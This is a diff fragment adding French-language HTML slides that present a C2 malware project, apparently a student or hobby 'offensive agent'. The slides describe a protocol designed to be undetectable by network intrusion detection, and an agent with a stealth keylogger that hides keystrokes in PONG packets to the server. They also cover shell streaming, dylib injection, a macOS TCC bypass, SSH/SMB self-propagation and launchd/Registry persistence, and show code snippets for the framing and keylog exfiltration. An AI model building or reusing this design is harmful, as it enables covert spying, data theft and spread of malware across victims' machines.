+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Déclaration Complète Class Socket &amp; Implementation</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">common/include/Socket.hpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Full Class Declaration -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Déclaration Complète de la Classe (RAII &amp; ITransport)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>class Socket : public ITransport {
+private:
+    socket_t    m_socket_fd;
+    std::string m_ip; uint16_t m_port;
+    uint8_t     m_session_key[16]{};
+public:
+    Socket(); ~Socket();
+    Socket(const Socket&amp;) = delete;            // Non-copiable
+    Socket&amp; operator=(const Socket&amp;) = delete;
+    Socket(Socket&amp;&amp; other) noexcept;            // RAII Move Constructor
+    Socket&amp; operator=(Socket&amp;&amp; other) noexcept;
+
+    bool connect(const std::string&amp; h, uint16_t p) override;
+    bool bindNode(const std::string&amp; ip, uint16_t p);
+    bool listen(int backlog = SOMAXCONN);
+    std::optional&lt;Socket&gt; acceptNode();
+    bool setKeepAlive(unsigned idle, unsigned intvl);
+    void close() noexcept;
+};</code></pre>
+        </div>
+
+        <!-- Implementation move constructor & close -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Implémentation RAII Move &amp; Close (`Socket.cpp`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>Socket::Socket(Socket&amp;&amp; o) noexcept
+  : m_socket_fd(std::exchange(o.m_socket_fd, INVALID_SOCKET)),
+    m_ip(std::move(o.m_ip)), m_port(o.m_port) {}
+
+void Socket::close() noexcept {
+  if (m_socket_fd != INVALID_SOCKET) {
+#ifdef _WIN32
+    ::closesocket(m_socket_fd);
+#else
+    ::close(m_socket_fd);
+#endif
+    m_socket_fd = INVALID_SOCKET;
+  }
+}</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. test_socket_creation</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. test_end_to_end_conn</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. test_socket_malleable</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. test_greeting_exchange</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. test_keepalive_probes (30s idle / 10s probe)</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 7 : CERCLE 2 — LA VOLUPTÉ (PROTOCOLE BINAIRE) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) du Cercle 2 -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
+        <img src="circle2.png" alt="2ème Cercle La Volupté" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="binary" class="w-7 h-7 text-primary animate-pulse"></i> 2ème Cercle — La Volupté (Protocol Binaire &amp; Encapsulation)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Framing Binaire Malleable &amp; Chiffrement AES-256-GCM (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_2 :: LUST_BINARY_PROTOCOL
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 2 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 2
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Développer un protocole binaire **évolutif et indétectable par la signature réseau** (NIDS/PCAP). Encapsuler la classe <code class="text-primary font-mono font-bold">Packet</code> C++17 avec sérialisation/désérialisation <code class="text-primary font-mono">serialize()</code> / <code class="text-primary font-mono">deserialize()</code> supportant **2 formats d'en-tête** (Legacy <code class="text-warn font-mono">0xDEADBEEF</code> fallback &amp; Malleable C2 polymorphe à 3 variantes sans aucun magic bytes). Chiffrement symétrique **AES-256-GCM** (IV 12B, Tag 16B) et validation d'intégrité HMAC-SHA256.
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DU PROTOCOLE BINAIRE MALLEABLE (GRAND & LISIBLE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center gap-2 uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <i data-lucide="layers" class="w-5 h-5 text-primary animate-pulse"></i> Schéma de Format Réseau (Wire Format) : Malleable C2 vs Legacy
+    </h3>
+    
+    <!-- Étape par Étape du Format Réseau Malleable avec Grand Texte Lisible -->
+    <div class="grid grid-cols-1 md:grid-cols-3 gap-3.5 text-center font-mono mt-3">
+      
+      <div class="p-3.5 rounded-xl bg-[rgba(0,255,65,0.12)] border-2 border-[rgba(0,255,65,0.45)] shadow-[0_0_15px_rgba(0,255,65,0.2)]">
+        <i data-lucide="shield-alert" class="w-6 h-6 text-primary mx-auto mb-1.5"></i>
+        <div class="font-bold text-white text-xs md:text-sm mb-1">1. En-tête Malleable 10B</div>
+        <p class="text-[11px] text-[#b0e2b6] leading-tight">
+          Masquage XOR avec <code class="text-primary font-bold">HMAC-SHA256(session_key, counter)[:10]</code>. Zero magic bytes. Dispersion polymorphe sur 3 variantes (<code class="text-white font-bold">VAR_0</code>, <code class="text-white font-bold">VAR_1</code>, <code class="text-white font-bold">VAR_2</code>).
+        </p>
+      </div>
+
+      <div class="p-3.5 rounded-xl bg-[rgba(0,229,255,0.12)] border-2 border-[rgba(0,229,255,0.45)] shadow-[0_0_15px_rgba(0,229,255,0.2)]">
+        <i data-lucide="lock" class="w-6 h-6 text-accent mx-auto mb-1.5"></i>
+        <div class="font-bold text-accent text-xs md:text-sm mb-1">2. Chiffrement AES-256-GCM</div>
+        <p class="text-[11px] text-[#a0e2f5] leading-tight">
+          IV aléatoire (12B) + Cyphertext de taille variable + Tag d'authentification GCM (16B) avec l'Opcode comme AAD.
+        </p>
+      </div>
+
+      <div class="p-3.5 rounded-xl bg-[rgba(255,183,0,0.12)] border-2 border-[rgba(255,183,0,0.45)] shadow-[0_0_15px_rgba(255,183,0,0.2)]">
+        <i data-lucide="history" class="w-6 h-6 text-warn mx-auto mb-1.5"></i>
+        <div class="font-bold text-warn text-xs md:text-sm mb-1">3. Fallback Legacy Automated</div>
+        <p class="text-[11px] text-[#f5e6a0] leading-tight">
+          Format de secours rétro-compatible <code class="text-warn font-bold">[0xDEADBEEF:4][opcode:2][size:4]</code> Big-Endian si pas de clé de session négociée.
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES ÉLÉMENTS LIVRÉS (GRANDE & EN POSITION CENTRALE) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Éléments Livrés du Protocole Binaire (~1200 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">Packet.cpp / Packet.hpp</code> : Sérialisation binaire byte-level (compatibilité ARM)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">Malleable C2 Header</code> : 10B masqués XOR polymorphes sans magic bytes</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">Legacy Header Fallback</code> : Format <code class="text-white">0xDEADBEEF</code> Big-Endian</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">CryptoContext Engine</code> : AES-256-GCM + HMAC-SHA256 Singleton</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">Payload Size Safeguard</code> : Limite stricte de 10 MiB en clair / 10 MiB + 28 octets sur le réseau</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Déclaration Complète Class Packet &amp; Implementation</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">common/include/Packet.hpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Full Class Declaration -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Déclaration Complète de la Classe Packet</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>class Packet {
+public:
+    static constexpr size_t MAX_PLAINTEXT_SIZE = 10 * 1024 * 1024;
+    static constexpr uint32_t LEGACY_MAGIC    = 0xDEADBEEF;
+
+    explicit Packet(uint16_t opcode, const std::string&amp; payload,
+                    const uint8_t* session_key, uint64_t counter);
+
+    std::vector&lt;uint8_t&gt; serialize() const;
+    static std::optional&lt;Packet&gt; deserialize(const std::vector&lt;uint8_t&gt;&amp; raw,
+                                              const uint8_t* key = nullptr,
+                                              uint64_t counter = 0);
+    uint16_t getOpcode() const;
+    const std::vector&lt;uint8_t&gt;&amp; getPayload() const;
+};</code></pre>
+        </div>
+
+        <!-- Implementation Malleable Mask -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Masquage Polymorphe XOR (`Packet.cpp`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>std::vector&lt;uint8_t&gt; Packet::buildMalleableMask(const uint8_t* key, uint64_t counter) {
+    std::vector&lt;uint8_t&gt; data(8);
+    for (int i = 0; i &lt; 8; ++i) data[7-i] = (counter &gt;&gt; (i*8)) &amp; 0xFF;
+    auto hmac = CryptoContext::hmacSha256(std::vector&lt;uint8_t&gt;(key, key+16), data);
+    hmac.resize(10);
+    return hmac;
+}</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. test_hmac_consistency</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. test_malleable_header</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. test_malleable_variants</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. test_legacy_fallback</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. test_max_payload_limit (10 MiB limit check)</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 8 : CERCLE 3 — LA GOURMANDISE (AGENTS FEATURES & FSM) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) du Cercle 3 -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
+        <img src="circle3.png" alt="3ème Cercle La Gourmandise" class="w-full h-full object-cover">
+      </div>
+      <div>
+        <h2 class="text-2xl md:text-3xl font-bold text-white tracking-tight flex items-center gap-2">
+          <i data-lucide="bot" class="w-7 h-7 text-primary animate-pulse"></i> 3ème Cercle — La Gourmandise (Agent Features &amp; FSM Architecture)
+        </h2>
+        <p class="text-xs md:text-sm font-mono text-[#a0cfa6]">Architecture Agent Offensif Multiplateforme (Basé sur <span class="text-accent">AUDIT_CYCLES.md</span> &amp; <span class="text-accent">CLIENT.md</span>)</p>
+      </div>
+    </div>
+    <span class="font-mono text-xs text-primary/80 border border-[rgba(0,255,65,0.4)] px-3 py-1.5 rounded bg-[rgba(0,255,65,0.08)] hidden md:inline-block">
+      // CIRCLE_3 :: GLUTTONY_AGENT_FSM
+    </span>
+  </div>
+
+  <!-- 1. TOUTE PREMIÈRE PLACE (TOP) : OBJECTIF CENTRAL DU CERCLE 3 (CARD GÉANTE & GRAND TEXTE) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,229,255,0.5)] bg-[rgba(2,14,20,0.95)] rounded-2xl shadow-[0_0_30px_rgba(0,229,255,0.25)]">
+    <h3 class="text-base md:text-lg font-bold text-accent mb-2 flex items-center gap-2 uppercase tracking-wider border-b border-[rgba(0,229,255,0.3)] pb-1.5">
+      <i data-lucide="target" class="w-5 h-5 text-accent animate-pulse"></i> Objectif Central du Cercle 3
+    </h3>
+    <p class="text-sm md:text-base text-[#c6f6cb] leading-relaxed font-sans font-medium">
+      Transformer le simple client TCP en un **Agent Offensif Autonome FSM** (Machine à États Finis) capable de s'exécuter sous macOS, Windows et Linux. L'agent encapsule les sous-systèmes d'infiltration : profiling matériel UUID unique, keylogger furtif avec thread de jitter &amp; piggybacking PONG, streaming shell via <code class="text-primary font-mono">popen()</code>, capture d'écran Objective-C++, scanning TCC/Entitlements, injection de dylib <code class="text-primary font-mono">MachInjector</code> et propagation réseau automatique.
+    </p>
+  </div>
+
+  <!-- 2. DEUXIÈME PLACE : HERO SCHÉMA DES FLUX D'ÉCHANGE CLIENT-SERVEUR (DATA FLOW) -->
+  <div class="glass-panel p-5 border-2 border-[rgba(0,255,65,0.5)] bg-[rgba(2,10,5,0.95)] rounded-2xl shadow-[0_0_35px_rgba(0,255,65,0.25)]">
+    <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center gap-2 uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+      <i data-lucide="workflow" class="w-5 h-5 text-primary animate-pulse"></i> Schéma de Communication Agent ⇄ Serveur C2 ⇄ Syscalls OS
+    </h3>
+    
+    <!-- Étapes du Flux Data Flow avec Texte Lisible -->
+    <div class="grid grid-cols-1 md:grid-cols-4 gap-2.5 text-center font-mono mt-3">
+      
+      <div class="p-3 rounded-xl bg-[rgba(0,255,65,0.1)] border border-[rgba(0,255,65,0.4)]">
+        <i data-lucide="fingerprint" class="w-5 h-5 text-primary mx-auto mb-1"></i>
+        <div class="font-bold text-white text-xs mb-1">1. Profiling System</div>
+        <p class="text-[10.5px] text-[#b0e2b6] leading-tight">
+          <code class="text-primary font-bold">SYS_REQ_INFO</code> ➔ UUID IOKit/Registry ➔ <code class="text-white font-bold">SYS_RES_INFO</code>
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(0,229,255,0.1)] border border-[rgba(0,229,255,0.4)]">
+        <i data-lucide="terminal" class="w-5 h-5 text-accent mx-auto mb-1"></i>
+        <div class="font-bold text-accent text-xs mb-1">2. Shell Streaming</div>
+        <p class="text-[10.5px] text-[#a0e2f5] leading-tight">
+          <code class="text-accent font-bold">CMD_EXEC</code> ➔ Streaming <code class="text-accent font-bold">popen()</code> (chunks 4096B + jitter 50-250ms)
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(255,183,0,0.1)] border border-[rgba(255,183,0,0.4)]">
+        <i data-lucide="keyboard" class="w-5 h-5 text-warn mx-auto mb-1"></i>
+        <div class="font-bold text-warn text-xs mb-1">3. Keylogger Piggyback</div>
+        <p class="text-[10.5px] text-[#f5e6a0] leading-tight">
+          <code class="text-warn font-bold">CGEventTap / WH_KEYBOARD_LL</code> ➔ Keystrokes cachées dans les paquets <code class="text-white font-bold">PONG</code>
+        </p>
+      </div>
+
+      <div class="p-3 rounded-xl bg-[rgba(168,85,247,0.1)] border border-[rgba(168,85,247,0.4)]">
+        <i data-lucide="syringe" class="w-5 h-5 text-purple-400 mx-auto mb-1"></i>
+        <div class="font-bold text-purple-300 text-xs mb-1">4. Injection &amp; TCC</div>
+        <p class="text-[10.5px] text-purple-200 leading-tight">
+          <code class="text-purple-400 font-bold">MachInjector</code> (dyld insertion + codesign) &amp; Contournement TCC DB
+        </p>
+      </div>
+
+    </div>
+  </div>
+
+  <!-- 3. TROISIÈME PLACE : CARD LISTE DES 5 SOUS-SYSTÈMES LIVRÉS (GRANDE & EN POSITION CENTRALE) -->
+  <div class="max-w-5xl mx-auto w-full">
+    <div class="glass-panel p-4 border-2 border-[rgba(0,255,65,0.45)] bg-[rgba(4,14,8,0.95)] rounded-2xl shadow-[0_0_25px_rgba(0,255,65,0.2)]">
+      <h3 class="text-sm md:text-base font-bold text-primary mb-3 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.3)] pb-2 tracking-wider">
+        <span><i data-lucide="package-check" class="w-5 h-5 text-primary inline mr-1.5"></i> 5 Sous-Systèmes Majeurs de l'Agent Offensif (~3500 LOC)</span>
+        <span class="text-xs md:text-sm text-accent font-bold">100% CONFORME ✓</span>
+      </h3>
+      <div class="grid grid-cols-1 md:grid-cols-2 gap-2.5 text-xs md:text-sm text-white/95">
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-primary font-bold">KeyLogger.cpp</code> : CGEventTap (macOS) / WH_KEYBOARD_LL (Win) / evdev (Linux)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,229,255,0.06)] border border-[rgba(0,229,255,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-accent shrink-0"></i> <span><code class="text-accent font-bold">ProcessProfiler.cpp</code> : Snapshot de process en cache 30s (`proc_listpids`/Toolhelp32)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(255,183,0,0.06)] border border-[rgba(255,183,0,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-warn shrink-0"></i> <span><code class="text-warn font-bold">ShellExecutor.cpp</code> : Streaming via `popen()` avec inter-chunk jitter (50-250ms)</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(168,85,247,0.06)] border border-[rgba(168,85,247,0.25)]"><i data-lucide="check-circle" class="w-4 h-4 text-purple-400 shrink-0"></i> <span><code class="text-purple-400 font-bold">MachInjector &amp; ScreenCapture</code> : DYLD_INSERT_LIBRARIES &amp; CGDisplayCapture JPEG</span></div>
+        <div class="flex items-center gap-2 p-1.5 rounded bg-[rgba(0,255,65,0.06)] border border-[rgba(0,255,65,0.25)] col-span-1 md:col-span-2"><i data-lucide="check-circle" class="w-4 h-4 text-primary shrink-0"></i> <span><code class="text-[#a0cfa6] font-bold">Propagator &amp; Persistence</code> : Autoreplication SSH/SMB passthrough &amp; launchd / Registry Run auto-start</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 4. QUATRIÈME PLACE : SNIPPETS COMPACTS (Gauche) + PREUVES DE TESTS (Droite) -->
+  <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+    
+    <!-- Code Snippets Complete & Compacts avec Scroll Interne -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,229,255,0.35)] bg-[rgba(2,10,16,0.9)] rounded-xl">
+      <h3 class="text-xs font-bold text-accent mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,229,255,0.2)] pb-1">
+        <span><i data-lucide="code-2" class="w-3.5 h-3.5 text-accent inline mr-1"></i> Déclaration Class Agent &amp; Handlers FSM</span>
+        <span class="text-[9.5px] text-[#a0cfa6]">client/include/Agent.hpp</span>
+      </h3>
+
+      <div class="space-y-1.5 max-h-[140px] overflow-auto custom-scrollbar pr-1">
+        <!-- Full Class Declaration snippet -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-accent mb-1">Architecture Machine à États (FSM)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>class Agent {
+private:
+    AgentState  m_state;
+    C2Transport m_transport;
+    ProcessProfiler m_profiler;
+    ShellExecutor   m_shell;
+    KeyLogger       m_keylogger;
+public:
+    void run(); void stop();
+    static void installPersistence(const std::string&amp; path, const std::string&amp; ip, uint16_t port);
+private:
+    void handleConnecting();
+    void handleDispatching(Packet&amp;&amp; packet);
+    void handleKeylogStart();
+    void handleShellExecution(Packet&amp;&amp; packet);
+};</code></pre>
+        </div>
+
+        <!-- Implementation PONG Keylog Piggyback -->
+        <div class="p-2 rounded bg-[rgba(0,0,0,0.6)] border border-[rgba(0,229,255,0.2)]">
+          <div class="text-[9px] font-bold text-primary mb-1">Piggybacking Keylog dans Paquets PONG (`Agent.cpp`)</div>
+          <pre class="text-[8.5px] text-white/90 font-mono leading-tight"><code>if (m_keylogger.hasData()) {
+    std::string keys = m_keylogger.dump();
+    m_transport.sendPacket(Opcode::PONG, keys);
+} else {
+    m_transport.sendPacket(Opcode::PONG, "");
+}</code></pre>
+        </div>
+      </div>
+    </div>
+
+    <!-- Preuves de Tests Audités (5 Suites Validées) -->
+    <div class="glass-panel p-3.5 border border-[rgba(0,255,65,0.35)] bg-[rgba(4,12,7,0.85)] rounded-xl flex flex-col justify-between">
+      <h3 class="text-xs font-bold text-primary mb-2 flex items-center justify-between uppercase border-b border-[rgba(0,255,65,0.2)] pb-1">
+        <span><i data-lucide="shield-check" class="w-3.5 h-3.5 text-primary inline mr-1"></i> Preuves de Tests Audités</span>
+        <span class="text-primary font-bold text-[10px]">ALL PASS ✓</span>
+      </h3>
+
+      <div class="grid grid-cols-2 gap-1.5 text-[9.5px]">
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">1. shell_test.cpp</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,255,65,0.08)] border border-[rgba(0,255,65,0.25)] text-white">
+          <span class="text-primary font-bold">2. keylogger_test.cpp</span> <span class="text-primary font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(0,229,255,0.08)] border border-[rgba(0,229,255,0.25)] text-white">
+          <span class="text-accent font-bold">3. process_profiler_test</span> <span class="text-accent font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(255,183,0,0.08)] border border-[rgba(255,183,0,0.25)] text-white">
+          <span class="text-warn font-bold">4. inject_e2e_test</span> <span class="text-warn font-bold">✓ PASS</span>
+        </div>
+        <div class="p-1.5 rounded bg-[rgba(168,85,247,0.08)] border border-[rgba(168,85,247,0.25)] text-white col-span-2 text-center">
+          <span class="text-purple-400 font-bold">5. tcc_packet_test.cpp &amp; screencapture_test</span> <span class="text-purple-400 font-bold">✓ PASS</span>
+        </div>
+      </div>
+    </div>
+
+  </div>
+
+</div>
+</section>
+
+<!-- ═══════════ DIAPOSITIVE 9 : CERCLE 4 — L'AVARICE (SERVEUR GUI QT6) ═══════════ -->
+<section data-background="#020403" class="slide-architecture">
+<div class="relative z-10 max-w-6xl mx-auto text-left font-mono space-y-4 max-h-[660px] overflow-y-auto custom-scrollbar pr-2">
+  
+  <!-- En-tête de Diapositive : Image Agrandie & Visible à côté du Titre du Cercle 4 -->
+  <div class="flex items-center justify-between border-b border-[rgba(0,255,65,0.35)] pb-2.5 gap-4">
+    <div class="flex items-center gap-4">
+      <!-- Vignette d'image VRAIMENT GRANDE et bien visible (112px / 128px) du Cercle 4 -->
+      <div class="w-28 h-28 md:w-32 md:h-32 rounded-full border-2 border-primary overflow-hidden shrink-0 shadow-[0_0_40px_#00ff41]">
